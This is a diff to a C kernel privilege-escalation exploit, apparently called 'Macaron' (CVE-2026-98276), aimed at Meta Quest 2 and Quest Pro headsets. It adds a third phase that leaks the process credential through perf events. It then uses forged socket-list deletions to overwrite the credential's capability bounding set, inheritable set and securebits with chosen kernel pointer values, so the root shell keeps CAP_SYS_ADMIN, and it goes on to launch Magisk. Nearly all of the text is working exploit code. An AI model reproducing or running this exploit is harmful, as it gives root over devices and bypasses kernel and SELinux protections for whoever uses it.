@@ -14,6 +14,11 @@
  *   Phase 2: the same fake-sock writes set cred->cap_effective and cap_permitted to
  *            controlled pointer values (granting CAP_SETGID/CAP_SETUID etc.); the
  *            loop then calls setgid(0)/setuid(0) and becomes uid 0.
+ *   Phase 3 (4.19 Quest 2 / Quest Pro only): a second fake-sock hit raises
+ *            cred->cap_bset and cred->cap_inheritable to writable pointer values whose
+ *            address bits form the capability mask.  A root exec derives its
+ *            permitted/effective sets from cap_bset|cap_inheritable, so the root child
+ *            shell retains CAP_SYS_ADMIN/CAP_DAC_OVERRIDE and Magisk post-ex can run.
  *   Post-ex (cleanup): as root, reload the SELinux policy (normal SID-preserving path)
  *            which restores policycap[] / android_netlink_* exactly, then setenforce 1.
  *            With -M, Singularity Magisk (tmpfs, no boot patch) is started first; its
@@ -43,6 +48,7 @@
 #include <string.h>
 #include <sys/ioctl.h>
 #include <sys/mman.h>
+#include <sys/prctl.h>
 #include <sys/resource.h>
 #include <sys/socket.h>
 #include <sys/stat.h>
@@ -71,6 +77,15 @@
 #ifndef MSG_NOSIGNAL
 #define MSG_NOSIGNAL 0x4000
 #endif
+#ifndef PR_CAPBSET_READ
+#define PR_CAPBSET_READ 23
+#endif
+#ifndef PR_GET_SECUREBITS
+#define PR_GET_SECUREBITS 27
+#endif
+
+#define CAP_TABLE_LAST 37
+#define CAP_LOW_MASK (((uint64_t)1 << (CAP_TABLE_LAST + 1)) - 1)
 
 /* ------------------------------------------------------------------ */
 /* embedded build inputs                                               */
@@ -132,11 +147,15 @@ struct macaron_target {
 	int feature_cfi;
 	int feature_io_uring;
 	int feature_af_unix_stream;
+	int feature_cap_bset_raise;
 
 	uint64_t cred_size;
 	uint64_t cred_alloc_size;
+	uint64_t cred_securebits;
+	uint64_t cred_cap_inheritable;
 	uint64_t cred_cap_permitted;
 	uint64_t cred_cap_effective;
+	uint64_t cred_cap_bset;
 
 	uint64_t sock_skc_family;
 	uint64_t sock_skc_portaddr_node;
@@ -209,6 +228,10 @@ static uint64_t g_kbase;
 static uint64_t g_freq;
 static uint64_t g_cred_addr;
 static uint64_t g_cap_val;
+static uint64_t g_cap_mask_bset;
+static uint64_t g_cap_securebits_val;
+static uint64_t g_cap_expected_inh;
+static int g_cap_signal_cap = -1;
 
 static volatile int g_stop;
 static int g_tfd = -1;
@@ -530,6 +553,22 @@ static int target_apply_json(struct macaron_target *t, const char *json)
 	if (json_get(json, "kernel.features.af_unix_stream", buf, sizeof(buf)) == 0 &&
 	    !strcmp(buf, "true"))
 		t->feature_af_unix_stream = 1;
+	if (json_get(json, "kernel.features.cap_bset_raise", buf, sizeof(buf)) == 0 &&
+	    !strcmp(buf, "true"))
+		t->feature_cap_bset_raise = 1;
+	if (t->feature_cap_bset_raise) {
+		if (target_get_u64(json, "structs.cred.fields.securebits",
+				   &t->cred_securebits) != 0 ||
+		    target_get_u64(json, "structs.cred.fields.cap_inheritable",
+				   &t->cred_cap_inheritable) != 0 ||
+		    target_get_u64(json, "structs.cred.fields.cap_bset",
+				   &t->cred_cap_bset) != 0) {
+			fprintf(stderr, "[-] target %s enables cap_bset_raise but lacks "
+				"cred securebits/cap_inheritable/cap_bset offsets\n",
+				t->name);
+			return -1;
+		}
+	}
 
 	t->max_attempts = (int)target_get_ll(json, "exploit.max_attempts", 200000);
 	t->pool_n = (int)target_get_ll(json, "exploit.pool", 512);
@@ -599,6 +638,27 @@ static int target_apply_json(struct macaron_target *t, const char *json)
 	    t->cred_cap_effective + 8 > t->cred_size) {
 		fprintf(stderr, "[-] target cred layout is invalid\n");
 		return -1;
+	}
+	if (t->feature_cap_bset_raise) {
+		if (t->cred_securebits + 8 > t->cred_size ||
+		    t->cred_cap_inheritable + 8 > t->cred_size ||
+		    t->cred_cap_bset + 8 > t->cred_size ||
+		    t->cred_securebits + 4 != t->cred_cap_inheritable ||
+		    t->cred_cap_inheritable == t->cred_cap_bset ||
+		    t->cred_cap_inheritable == t->cred_cap_permitted ||
+		    t->cred_cap_inheritable == t->cred_cap_effective ||
+		    t->cred_cap_bset == t->cred_cap_permitted ||
+		    t->cred_cap_bset == t->cred_cap_effective) {
+			fprintf(stderr, "[-] target cap_bset_raise cred layout is invalid\n");
+			return -1;
+		}
+		if (t->cred_alloc_size < t->cred_size + 16) {
+			fprintf(stderr, "[-] target cred alloc has no safe mask scratch "
+				"padding (size=%llu alloc=%llu)\n",
+				(unsigned long long)t->cred_size,
+				(unsigned long long)t->cred_alloc_size);
+			return -1;
+		}
 	}
 #define IN_SLOT(field, size) do { \
 		if (t->field + (size) > t->fake_slot_size) { \
@@ -1010,6 +1070,23 @@ static void build_fake_page(void)
 		     selinux + g_t.selinux_initialized);
 		tp64(t, g_t.sock_skc_node, 0);
 		tp64(t, g_t.sock_skc_node + 8, selinux + g_t.selinux_enforcing);
+	} else if (g_phase == 3) {
+		/*
+		 * Phase 3: raise cap_bset and clear Q2's locked SECURE_NOROOT.
+		 * Each hlist deletion stores next into *pprev and writes pprev
+		 * into next->pprev (i.e. next+8).  The skc_node deletion writes
+		 * a writable pointer into cap_bset.  The portaddr deletion writes
+		 * an aligned writable pointer at cred->securebits: its low 32 bits
+		 * clear securebits and its high 32 bits become the low half of
+		 * cap_inheritable (the upper half stays zero).  The +8 stores land
+		 * in modprobe_path scratch or cred allocation padding.
+		 */
+		tp64(t, g_t.sock_skc_portaddr_node, g_cap_securebits_val);
+		tp64(t, g_t.sock_skc_portaddr_node + 8,
+		     g_cred_addr + g_t.cred_securebits);
+		tp64(t, g_t.sock_skc_node, g_cap_mask_bset);
+		tp64(t, g_t.sock_skc_node + 8,
+		     g_cred_addr + g_t.cred_cap_bset);
 	} else {
 		tp64(t, g_t.sock_skc_portaddr_node, g_cap_val + g_t.v2_delta);
 		tp64(t, g_t.sock_skc_portaddr_node + 8,
@@ -1345,7 +1422,7 @@ static int attach_nlattr_filter(int fd, int nscan)
 	return r;
 }
 
-static uint64_t perf_cred_leak(void)
+static uint64_t perf_cred_leak(uid_t target_uid)
 {
 	struct perf_event_attr pe;
 	struct perf_event_mmap_page *meta;
@@ -1390,10 +1467,10 @@ static uint64_t perf_cred_leak(void)
 	ioctl(fd, PERF_EVENT_IOC_RESET, 0);
 	ioctl(fd, PERF_EVENT_IOC_ENABLE, 0);
 	errno = 0;
-	sr = syscall(SYS_setuid, 2000);
+	sr = syscall(SYS_setuid, target_uid);
 	if (sr != 0)
-		fprintf(stderr, "[!] raw setuid(2000) -> %ld errno=%d\n", sr,
-			errno);
+		fprintf(stderr, "[!] raw setuid(%u) -> %ld errno=%d\n",
+			(unsigned)target_uid, sr, errno);
 	ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
 	__sync_synchronize();
 	head = meta->data_head;
@@ -1462,6 +1539,296 @@ static uint64_t perf_cred_leak(void)
 		fprintf(stderr, "[-] cred leak: no prepare_creds alloc "
 			"(samples=%d)\n", samples);
 	return found;
+}
+
+/* ------------------------------------------------------------------ */
+/* 4.19 Q2 / Quest Pro Phase 3: raise cap_bset + cap_inheritable        */
+/* ------------------------------------------------------------------ */
+
+/*
+ * The capability masks written into cred are kernel pointers (they must be
+ * valid writable addresses for the hlist "next->pprev = pprev" store).  Use
+ * pointer address bits as the masks and pick two writable pointers whose union
+ * covers the capabilities needed by the root exec/post-ex.
+ */
+struct cap_prio {
+	unsigned char bit;
+	const char *name;
+	unsigned char weight;
+};
+
+static const struct cap_prio g_cap_prio[] = {
+	{0, "CHOWN", 2}, {1, "DAC_OVERRIDE", 5},
+	{2, "DAC_READ_SEARCH", 1}, {3, "FOWNER", 3},
+	{4, "FSETID", 2}, {5, "KILL", 1},
+	{6, "SETGID", 3}, {7, "SETUID", 3},
+	{8, "SETPCAP", 1}, {9, "LINUX_IMMUTABLE", 1},
+	{10, "NET_BIND_SERVICE", 1}, {11, "NET_BROADCAST", 1},
+	{12, "NET_ADMIN", 1}, {13, "NET_RAW", 1},
+	{14, "IPC_LOCK", 1}, {15, "IPC_OWNER", 1},
+	{16, "SYS_MODULE", 1}, {17, "SYS_RAWIO", 1},
+	{18, "SYS_CHROOT", 2}, {19, "SYS_PTRACE", 1},
+	{20, "SYS_PACCT", 1}, {21, "SYS_ADMIN", 8},
+	{22, "SYS_BOOT", 1}, {23, "SYS_NICE", 1},
+	{24, "SYS_RESOURCE", 1}, {25, "SYS_TIME", 1},
+	{26, "SYS_TTY_CONFIG", 1}, {27, "MKNOD", 3},
+	{28, "LEASE", 1}, {29, "AUDIT_WRITE", 2},
+	{30, "AUDIT_CONTROL", 1}, {31, "SETFCAP", 4},
+	{32, "MAC_OVERRIDE", 4}, {33, "MAC_ADMIN", 5},
+	{34, "SYSLOG", 1}, {35, "WAKE_ALARM", 1},
+	{36, "BLOCK_SUSPEND", 1}, {37, "AUDIT_READ", 1},
+};
+
+static int read_cap_status(uint64_t *bnd, uint64_t *inh)
+{
+	FILE *f = fopen("/proc/self/status", "r");
+	char line[256];
+	unsigned long long b = 0, i = 0;
+	int got_b = 0, got_i = 0;
+
+	if (!f)
+		return -1;
+	while (fgets(line, sizeof(line), f)) {
+		if (!strncmp(line, "CapBnd:", 7)) {
+			if (sscanf(line + 7, "%llx", &b) == 1)
+				got_b = 1;
+		} else if (!strncmp(line, "CapInh:", 7)) {
+			if (sscanf(line + 7, "%llx", &i) == 1)
+				got_i = 1;
+		}
+	}
+	fclose(f);
+	if (!got_b || !got_i)
+		return -1;
+	if (bnd)
+		*bnd = (uint64_t)b;
+	if (inh)
+		*inh = (uint64_t)i;
+	return 0;
+}
+
+static int cap_union_score(uint64_t u)
+{
+	int score = __builtin_popcountll(u & CAP_LOW_MASK);
+	size_t i;
+
+	for (i = 0; i < sizeof(g_cap_prio) / sizeof(g_cap_prio[0]); i++)
+		if (u & (1ULL << g_cap_prio[i].bit))
+			score += g_cap_prio[i].weight;
+	return score;
+}
+
+static const char *cap_name(unsigned bit)
+{
+	size_t i;
+
+	for (i = 0; i < sizeof(g_cap_prio) / sizeof(g_cap_prio[0]); i++)
+		if (g_cap_prio[i].bit == bit)
+			return g_cap_prio[i].name;
+	return "?";
+}
+
+static uint64_t cap_critical_mask(void)
+{
+	static const unsigned char critical[] = {
+		0, 1, 3, 4, 6, 7, 18, 21, 27, 31, 33,
+	};
+	uint64_t m = 0;
+	size_t i;
+
+	for (i = 0; i < sizeof(critical); i++)
+		m |= 1ULL << critical[i];
+	return m;
+}
+
+static void print_cap_mask_missing(uint64_t u)
+{
+	static const unsigned char critical[] = {
+		0, 1, 3, 4, 6, 7, 18, 21, 27, 31, 33,
+	};
+	int first = 1;
+	size_t i;
+
+	for (i = 0; i < sizeof(critical); i++) {
+		unsigned bit = critical[i];
+
+		if (!(u & (1ULL << bit))) {
+			if (first) {
+				fprintf(stderr, "[!] cap mask lacks critical:");
+				first = 0;
+			}
+			fprintf(stderr, " %s", cap_name(bit));
+		}
+	}
+	if (!first)
+		fprintf(stderr, "\n");
+}
+
+static int best_cap_masks_for_cred(uint64_t cred_addr, uint64_t initial_inh,
+				   uint64_t *securebits_out,
+				   uint64_t *bset_out, uint64_t *union_out,
+				   int *score_out)
+{
+	uint64_t modbase = g_kbase + g_t.modprobe_path;
+	uint64_t cred_lo = g_t.cred_size;
+	uint64_t cred_hi = g_t.cred_alloc_size - 16;
+	uint64_t io, co, best_u = 0, best_sb = 0, best_bset = 0;
+	int best_score = -1;
+
+	if (cred_hi < cred_lo || g_t.cred_alloc_size < g_t.cred_size + 16) {
+		fprintf(stderr, "[-] target cred padding is too small for cap masks\n");
+		return -1;
+	}
+	/* The securebits pointer must clear securebits[5:0], hence 64-byte aligned. */
+	for (io = 0; io <= 0xf0; io++) {
+		uint64_t msb = modbase + io;
+		uint64_t inh;
+
+		if (msb & 0x3f)
+			continue;
+		inh = (initial_inh & 0xffffffff00000000ULL) |
+		      ((msb >> 32) & 0xffffffffULL);
+		for (co = 0; co <= 0xf0; co++) {
+			uint64_t mbset = modbase + co;
+			uint64_t u = (mbset | inh) & CAP_LOW_MASK;
+			int score = cap_union_score(u);
+
+			if (score > best_score) {
+				best_score = score;
+				best_u = u;
+				best_sb = msb;
+				best_bset = mbset;
+			}
+		}
+		for (co = cred_lo; co <= cred_hi; co++) {
+			uint64_t mbset = cred_addr + co;
+			uint64_t u = (mbset | inh) & CAP_LOW_MASK;
+			int score = cap_union_score(u);
+
+			if (score > best_score) {
+				best_score = score;
+				best_u = u;
+				best_sb = msb;
+				best_bset = mbset;
+			}
+		}
+	}
+	if (best_score < 0) {
+		fprintf(stderr, "[-] no writable pointer pair for cap masks\n");
+		return -1;
+	}
+	if (securebits_out)
+		*securebits_out = best_sb;
+	if (bset_out)
+		*bset_out = best_bset;
+	if (union_out)
+		*union_out = best_u;
+	if (score_out)
+		*score_out = best_score;
+	return 0;
+}
+
+static int setup_cap_raise_phase3(void)
+{
+	uint64_t bnd = 0, inh = 0, msb = 0, mbset = 0, u = 0;
+	int score = -1, valid = 0, accepted = 0;
+	int try;
+
+	if (read_cap_status(&bnd, &inh) != 0) {
+		fprintf(stderr, "[-] cannot read capability status before phase 3\n");
+		return -1;
+	}
+	printf("[*] phase3: current CapBnd=%#llx CapInh=%#llx; selecting root cred/masks\n",
+	       (unsigned long long)bnd, (unsigned long long)inh);
+	/*
+	 * Phase 2's setuid(0) allocated a new current cred.  Re-leak it, and if
+	 * the resulting pointer address space cannot provide all critical
+	 * capability bits (bits 32/33 and low-byte bits depend on the object
+	 * address), allocate another cred with setuid(0) and try again.
+	 */
+	for (try = 0; try < 64; try++) {
+		uint64_t cred = perf_cred_leak(0);
+		uint64_t inh_after;
+
+		valid = 0;
+		if (!cred)
+			continue;
+		if (best_cap_masks_for_cred(cred, inh, &msb, &mbset, &u,
+					    &score) != 0)
+			continue;
+		inh_after = (inh & 0xffffffff00000000ULL) |
+			    ((msb >> 32) & 0xffffffffULL);
+		valid = 1;
+		g_cred_addr = cred;
+		g_cap_securebits_val = msb;
+		g_cap_mask_bset = mbset;
+		g_cap_expected_inh = inh_after;
+		printf("[*] phase3 try %d: cred=%#llx union=%#llx score=%d\n",
+		       try + 1, (unsigned long long)cred,
+		       (unsigned long long)u, score);
+		if ((u & cap_critical_mask()) == cap_critical_mask()) {
+			accepted = 1;
+			break;
+		}
+	}
+	if (!valid) {
+		fprintf(stderr, "[-] phase3 root cred/mask selection failed\n");
+		return -1;
+	}
+	g_cap_signal_cap = -1;
+	for (unsigned c = 0; c <= CAP_TABLE_LAST; c++) {
+		if ((g_cap_mask_bset & (1ULL << c)) &&
+		    !(bnd & (1ULL << c))) {
+			g_cap_signal_cap = (int)c;
+			break;
+		}
+	}
+	if (g_cap_signal_cap < 0) {
+		for (unsigned c = 0; c <= CAP_TABLE_LAST; c++) {
+			if (g_cap_mask_bset & (1ULL << c)) {
+				g_cap_signal_cap = (int)c;
+				break;
+			}
+		}
+	}
+	if (g_cap_signal_cap < 0) {
+		fprintf(stderr, "[-] selected cap_bset pointer has no capability bits\n");
+		return -1;
+	}
+	g_phase = 3;
+	build_fake_page();
+	printf("[+] phase3: root cred=%#llx cap_bset_val=%#llx securebits_val=%#llx "
+	       "cap_inheritable=%#llx union=%#llx (%d caps) signal_cap=%s\n",
+	       (unsigned long long)g_cred_addr,
+	       (unsigned long long)g_cap_mask_bset,
+	       (unsigned long long)g_cap_securebits_val,
+	       (unsigned long long)g_cap_expected_inh,
+	       (unsigned long long)u, __builtin_popcountll(u),
+	       cap_name((unsigned)g_cap_signal_cap));
+	if (!accepted)
+		fprintf(stderr, "[!] no root cred/mask candidate covered every critical "
+			"capability after 64 tries\n");
+	print_cap_mask_missing(u);
+	return 0;
+}
+
+static int cap_raise_done(void)
+{
+	uint64_t bnd = 0, inh = 0;
+	uint32_t securebits;
+
+	if (g_cap_signal_cap >= 0 &&
+	    prctl(PR_CAPBSET_READ, g_cap_signal_cap, 0, 0, 0) != 1)
+		return 0;
+	if (read_cap_status(&bnd, &inh) != 0)
+		return 0;
+	if ((bnd & CAP_LOW_MASK) != (g_cap_mask_bset & CAP_LOW_MASK) ||
+	    inh != g_cap_expected_inh)
+		return 0;
+	securebits = (uint32_t)prctl(PR_GET_SECUREBITS, 0, 0, 0, 0);
+	if (securebits != (uint32_t)g_cap_securebits_val)
+		return 0;
+	return 1;
 }
 
 /* ------------------------------------------------------------------ */
@@ -1840,8 +2207,9 @@ static int root_payload(void)
 
 	/*
 	 * The forged credential's bitmasks are pointer values, so the main thread
-	 * may lack CAP_FOWNER/DAC_OVERRIDE.  A shell exec'd while uid==0 regains
-	 * the full capability set; use it for proof writing, Magisk and commands.
+	 * may lack CAP_FOWNER/DAC_OVERRIDE.  A shell exec'd while uid==0 derives
+	 * its permitted/effective sets from cap_bset|cap_inheritable: Phase 3 raises
+	 * those for Q2/Quest Pro, and Quest 3/3S already have a full bounding set.
 	 */
 	snprintf(cmd, sizeof(cmd),
 		 "printf 'uid=0 euid=0 -- CVE-2026-98276 Macaron\\n' > %s && "
@@ -1953,6 +2321,7 @@ int main(int argc, char **argv)
 	uint64_t t0;
 	int i, rooted = 0;
 	int phase2_start = -1;
+	int phase3_start = -1;
 	int root_rc = 0;
 	uint64_t kbase_override = 0;
 	const char *target_arg = NULL;
@@ -2088,10 +2457,11 @@ int main(int argc, char **argv)
 	       g_t.name, g_t.build_incremental, g_pool_n, g_scans, g_spray,
 	       (unsigned long long)g_close_delay_ns);
 	printf("[*] kernel=%s text_static=%#llx (target: %s) cfi=%d io_uring=%d "
-	       "af_unix_stream=%d reclaim=%s kaslr_reg=%s\n",
+	       "af_unix_stream=%d cap_bset_raise=%d reclaim=%s kaslr_reg=%s\n",
 	       g_t.kernel_release, (unsigned long long)g_t.text_static,
 	       target_arg, g_t.feature_cfi, g_t.feature_io_uring,
-	       g_t.feature_af_unix_stream, reclaim_name(g_reclaim_mode),
+	       g_t.feature_af_unix_stream, g_t.feature_cap_bset_raise,
+	       reclaim_name(g_reclaim_mode),
 	       g_t.kaslr_leak_register);
 	if (g_drop_uid >= 0) {
 		if (setresgid(g_drop_uid, g_drop_uid, g_drop_uid) != 0 ||
@@ -2162,7 +2532,7 @@ int main(int argc, char **argv)
 				printf("[+] phase1 ok at attempt %d (%.2fs)\n",
 				       i + 1,
 				       (double)ticks_ns(rd_cnt() - t0) / 1e9);
-				g_cred_addr = perf_cred_leak();
+				g_cred_addr = perf_cred_leak(2000);
 				if (!g_cred_addr) {
 					fprintf(stderr, "[-] cred leak failed\n");
 					break;
@@ -2176,16 +2546,34 @@ int main(int argc, char **argv)
 				       (unsigned long long)g_cred_addr,
 				       (unsigned long long)g_cap_val);
 			}
-		} else {
+		} else if (g_phase == 2) {
 			syscall(SYS_setgid, 0);
 			syscall(SYS_setuid, 0);
 			if (getuid() == 0) {
-				rooted = 1;
 				printf("[+] ROOT at attempt %d (phase2 %d, "
 				       "%.2fs)\n", i + 1,
 				       i + 1 - phase2_start,
 				       (double)ticks_ns(rd_cnt() - t0) / 1e9);
+				if (g_t.feature_cap_bset_raise) {
+					if (setup_cap_raise_phase3() == 0) {
+						phase3_start = i + 1;
+						continue;
+					}
+					fprintf(stderr, "[!] phase3 cap_bset raise "
+						"setup failed; continuing without it\n");
+				}
+				rooted = 1;
 				syscall(SYS_setgid, 0);
+				root_rc = root_payload();
+				break;
+			}
+		} else {
+			if (cap_raise_done()) {
+				rooted = 1;
+				printf("[+] cap_bset raised at attempt %d (phase3 %d, "
+				       "%.2fs)\n", i + 1,
+				       i + 1 - phase3_start,
+				       (double)ticks_ns(rd_cnt() - t0) / 1e9);
 				root_rc = root_payload();
 				break;
 			}
@@ -2201,11 +2589,18 @@ int main(int argc, char **argv)
 			       (double)ticks_ns(rd_cnt() - t0) / 1e9);
 	}
 	if (!rooted) {
-		printf("[-] no root after %d attempts (%.2fs)\n", i,
-		       (double)ticks_ns(rd_cnt() - t0) / 1e9);
-		if (g_phase == 2)
-			fprintf(stderr, "[-] SELinux is permissive (initialized=1); "
-				"reboot the device to restore it.\n");
+		if (getuid() == 0) {
+			fprintf(stderr, "[!] cap_bset raise did not complete after %d "
+				"attempts; continuing as root without it\n", i);
+			rooted = 1;
+			root_rc = root_payload();
+		} else {
+			printf("[-] no root after %d attempts (%.2fs)\n", i,
+			       (double)ticks_ns(rd_cnt() - t0) / 1e9);
+			if (g_phase >= 2)
+				fprintf(stderr, "[-] SELinux is permissive (initialized=1); "
+					"reboot the device to restore it.\n");
+		}
 	}
 	g_stop = 1;
 	{
